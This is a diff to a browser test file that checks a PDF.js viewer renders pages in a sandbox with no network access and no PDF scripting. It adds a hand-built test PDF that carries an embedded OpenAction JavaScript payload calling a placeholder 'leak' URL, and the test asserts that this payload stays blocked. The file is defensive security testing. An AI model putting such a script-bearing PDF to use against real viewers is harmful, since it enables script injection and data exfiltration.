@@ -1,17 +1,55 @@
 import test from 'node:test';
 import assert from 'node:assert/strict';
 import { createRequire } from 'node:module';
+import { fileURLToPath } from 'node:url';
 import { createServer } from 'vite';
 import { chromium } from '@playwright/test';
-const { PDFDocument } = createRequire(new URL('../../api/package.json', import.meta.url))('pdf-lib');
+
+const webRoot = fileURLToPath(new URL('..', import.meta.url));
+
+function buildSyntheticPdfBytes() {
+  const stream1 = 'BT /F1 12 Tf 20 150 Td (Synthetic certificate) Tj ET';
+  const stream2 = 'BT /F1 12 Tf 20 150 Td (Second page) Tj ET';
+  const objects = [
+    '1 0 obj\n<< /Type /Catalog /Pages 2 0 R /OpenAction << /S /JavaScript /JS (globalThis.PDF_SCRIPT_EXECUTED = true; fetch("https://example.test/leak");) >> >>\nendobj\n',
+    '2 0 obj\n<< /Type /Pages /Kids [3 0 R 4 0 R] /Count 2 >>\nendobj\n',
+    '3 0 obj\n<< /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200] /Resources << /Font << /F1 5 0 R >> >> /Contents 6 0 R >>\nendobj\n',
+    '4 0 obj\n<< /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200] /Resources << /Font << /F1 5 0 R >> >> /Contents 7 0 R >>\nendobj\n',
+    '5 0 obj\n<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>\nendobj\n',
+    `6 0 obj\n<< /Length ${Buffer.byteLength(stream1, 'latin1')} >>\nstream\n${stream1}\nendstream\nendobj\n`,
+    `7 0 obj\n<< /Length ${Buffer.byteLength(stream2, 'latin1')} >>\nstream\n${stream2}\nendstream\nendobj\n`,
+  ];
+  let body = '%PDF-1.4\n';
+  const offsets = [0];
+  for (const obj of objects) {
+    offsets.push(Buffer.byteLength(body, 'latin1'));
+    body += obj;
+  }
+  const xrefStart = Buffer.byteLength(body, 'latin1');
+  let xref = `xref\n0 ${objects.length + 1}\n0000000000 65535 f \n`;
+  for (let i = 1; i < offsets.length; i += 1) {
+    xref += `${String(offsets[i]).padStart(10, '0')} 00000 n \n`;
+  }
+  const trailer = `trailer\n<< /Size ${objects.length + 1} /Root 1 0 R >>\nstartxref\n${xrefStart}\n%%EOF\n`;
+  return new Uint8Array(Buffer.from(body + xref + trailer, 'latin1'));
+}
+
+async function createSamplePdfBytes() {
+  try {
+    const { PDFDocument } = createRequire(new URL('../../api/package.json', import.meta.url))('pdf-lib');
+    const pdf = await PDFDocument.create();
+    pdf.addPage([200, 200]).drawText('Synthetic certificate');
+    pdf.addPage([200, 200]).drawText('Second page');
+    pdf.addJavaScript('blocked', 'globalThis.PDF_SCRIPT_EXECUTED = true; fetch("https://example.test/leak");');
+    return await pdf.save();
+  } catch {
+    return buildSyntheticPdfBytes();
+  }
+}
 
 test('PDF.js renders one page on demand in an opaque, network-blocked sandbox without PDF scripting', { timeout: 120000 }, async () => {
-  const pdf = await PDFDocument.create();
-  pdf.addPage([200, 200]).drawText('Synthetic certificate');
-  pdf.addPage([200, 200]).drawText('Second page');
-  pdf.addJavaScript('blocked', 'globalThis.PDF_SCRIPT_EXECUTED = true; fetch("https://example.test/leak");');
-  const bytes = await pdf.save();
-  const server = await createServer({ server: { host: '127.0.0.1', port: 0, hmr: false }, appType: 'spa' });
+  const bytes = await createSamplePdfBytes();
+  const server = await createServer({ root: webRoot, server: { host: '127.0.0.1', port: 0, hmr: false }, appType: 'spa' });
   await server.listen();
   let browser;
   try {
@@ -45,9 +83,14 @@ test('PDF.js renders one page on demand in an opaque, network-blocked sandbox wi
       let networkBlocked = false;
       try { void parent.document.body; } catch { parentBlocked = true; }
       try { await fetch('https://example.test/leak'); } catch { networkBlocked = true; }
-      return { origin: self.origin, parentBlocked, networkBlocked, scriptExecuted: globalThis.PDF_SCRIPT_EXECUTED === true,
+      return {
+        origin: self.origin,
+        parentBlocked,
+        networkBlocked,
+        scriptExecuted: globalThis.PDF_SCRIPT_EXECUTED === true,
         area: document.getElementById('page').width * document.getElementById('page').height,
-        annotations: document.querySelectorAll('a,input,form,object,embed').length };
+        annotations: document.querySelectorAll('a,input,form,object,embed').length,
+      };
     });
     assert.deepEqual({ ...security, area: 0 }, { origin: 'null', parentBlocked: true, networkBlocked: true, scriptExecuted: false, area: 0, annotations: 0 });
     assert.ok(security.area > 0 && security.area <= 4_000_000);
@@ -56,5 +99,8 @@ test('PDF.js renders one page on demand in an opaque, network-blocked sandbox wi
     await page.getByRole('button', { name: 'Đóng', exact: true }).click();
     assert.equal(await page.locator('iframe').count(), 0);
     assert.deepEqual(errors, []);
-  } finally { if (browser) await browser.close(); await server.close(); }
+  } finally {
+    if (browser) await browser.close();
+    await server.close();
+  }
 });
